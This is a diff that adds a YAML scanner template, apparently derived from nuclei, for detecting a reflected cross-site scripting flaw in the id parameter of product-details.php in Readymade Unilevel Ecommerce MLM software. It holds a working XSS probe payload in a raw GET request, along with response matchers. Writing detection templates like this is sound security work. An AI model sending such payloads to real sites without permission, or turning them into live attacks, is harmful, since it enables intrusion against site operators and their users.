@@ -1,0 +1,34 @@
+id: readymade-unilevel-xss
+name: Readymade Unilevel Ecommerce MLM - Cross-Site Scripting
+author: s4e-io
+severity: high
+description: Readymade Unilevel Ecommerce software has xss vulnerability in product-details.php?id
+tags:
+- ecommerce
+- readymade
+- xss
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/179886/ReadyMade-Unilevel-Ecommerce-MLM-Blind-SQL-Injection-Cross-Site-Scripting.html
+info:
+  imported-from: nuclei
+variables:
+  num1: '4189'
+requests:
+- raw:
+  - 'GET /product-details.php?id=1"><img/src/onerror=.1|alert`4189`+class=4189> HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "><img/src/onerror=.1|alert`4189` class=4189>", "user_login_id")
+    - contains(content_type, "text/html")
+    - status_code == 200
